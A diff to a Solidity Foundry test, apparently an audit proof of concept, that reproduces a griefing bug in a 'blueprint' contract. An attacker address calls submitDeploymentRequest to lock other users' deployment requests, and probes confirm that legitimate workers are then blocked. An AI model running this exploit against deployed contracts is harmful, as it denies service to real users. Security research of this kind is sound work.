@@ -1,52 +1,63 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
+import "./MockERC721.sol";
 
 contract Exploit_509_L05_r1 is ExhibitHarness {
-    address constant VICTIM = address(0xCAFE);
-    address constant WORKER2 = address(0x1234);
-    address constant ATTACKER = address(0xBEEF);
+    MockERC721 nft;
+    address userA = address(0xA1);
+    address userB = address(0xB2);
+    address attacker = address(0xBAD);
+    address worker2 = address(0x2222);
+    address worker3 = address(0x3333);
+    bytes32 projectId1 = keccak256("project1");
+    bytes32 projectId2 = keccak256("project2");
+    bytes32 request1;
+    bytes32 request2;
+    string base64Proposal = "proposal";
+    string serverURL = "https://example.com";
 
-    function exploit() internal override {
+    function _setup() private {
         _impact("token_decimals", 18);
-        _victim(VICTIM);
-        _attacker(ATTACKER);
-        _protocol(address(blueprint));
+        nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
+        nft.mint(userA, 1);
+        nft.mint(userB, 2);
+        blueprint.addWhitelistAddress(userA);
+        blueprint.addWhitelistAddress(userB);
 
-        // Probe BEFORE: legitimate worker picks up an open request -> succeeds
-        bytes32 projA = bytes32(uint256(0xA1));
-        bytes32 reqA = _createRequest(VICTIM, projA, "proposalA");
-        bytes memory pickupA = abi.encodeCall(BlueprintCore.submitDeploymentRequest, (projA, reqA));
-        vm.prank(WORKER2);
-        bool okBefore = _probe("legitWorkerPickup", address(blueprint), pickupA);
-        assertTrue(okBefore, "legit pickup should succeed before attack");
+        vm.prank(userA);
+        request1 = blueprint.createAgentWithWhitelistUsers(projectId1, base64Proposal, dummyAddress, serverURL, 1);
 
-        // Attack: attacker worker locks many requests cheaply, no quota/bond
-        uint256 gasBefore = gasleft();
-        for (uint256 i = 0; i < 5; i++) {
-            bytes32 proj = bytes32(uint256(0xB0 + i));
-            bytes32 req = _createRequest(VICTIM, proj, "proposalB");
-            vm.prank(ATTACKER);
-            bool accepted = blueprint.submitDeploymentRequest(proj, req);
-            assertTrue(accepted, "attacker pickup failed");
-        }
-        uint256 gasUsed = gasBefore - gasleft();
-        assertLt(gasUsed, 1_000_000, "locks should be cheap");
+        vm.prank(userB);
+        request2 = blueprint.createAgentWithWhitelistUsers(projectId2, base64Proposal, dummyAddress, serverURL, 2);
 
-        // Project B: attacker pre-empts, then fresh legit worker pickup must revert
-        bytes32 projB = bytes32(uint256(0xC1));
-        bytes32 reqB = _createRequest(VICTIM, projB, "proposalC");
-        vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(projB, reqB);
-
-        bytes memory pickupB = abi.encodeCall(BlueprintCore.submitDeploymentRequest, (projB, reqB));
-        vm.prank(WORKER2);
-        bool okAfter = _probe("legitWorkerPickup", address(blueprint), pickupB);
-        assertFalse(okAfter, "legit pickup should be blocked after attacker lock");
+        _attacker(attacker);
     }
 
-    function _createRequest(address user, bytes32 proj, string memory prop) private returns (bytes32) {
-        vm.prank(user);
-        return blueprint.createProjectIDAndDeploymentRequest(proj, prop, "https://app.crestal.network");
+    function exploit() internal override {
+        _setup();
+
+        vm.prank(worker2);
+        bool okBefore = _probe(
+            "workerPickup",
+            address(blueprint),
+            abi.encodeWithSelector(BlueprintCore.submitDeploymentRequest.selector, projectId1, request1)
+        );
+        assertTrue(okBefore, "before probe failed");
+
+        vm.prank(attacker);
+        blueprint.submitDeploymentRequest(projectId2, request2);
+
+        vm.prank(worker3);
+        bool okAfter = _probe(
+            "workerPickup",
+            address(blueprint),
+            abi.encodeWithSelector(BlueprintCore.submitDeploymentRequest.selector, projectId2, request2)
+        );
+        assertFalse(okAfter, "after probe succeeded");
+
+        (, address deployWorker) = blueprint.requestDeploymentStatus(request2);
+        assertEq(deployWorker, attacker, "deployWorker not attacker");
     }
 }
